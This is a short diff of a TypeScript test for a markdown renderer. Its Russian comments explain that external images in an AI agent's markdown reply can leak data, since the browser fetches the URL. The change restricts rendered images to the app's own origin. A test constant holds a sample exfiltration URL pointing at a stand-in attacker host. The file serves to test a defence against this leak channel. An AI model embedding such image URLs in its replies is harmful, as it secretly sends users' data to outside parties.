@@ -7,7 +7,8 @@ import { MarkdownRenderer } from "./MarkdownRenderer";
 
 // Integration: правило картинок в markdown-ответе агента. Внешняя картинка —
 // канал утечки: браузер сам запрашивает адрес, в который агент мог вписать
-// данные. Рендерер пропускает только свой origin, data:image/ и blob:.
+// данные. Рендерер пропускает только картинки со своего origin; data: и blob:
+// в markdown не проходят (их оставляет только CSP — остальному интерфейсу).
 
 const FOREIGN = "https://evil.example/leak.png?d=secret";
 
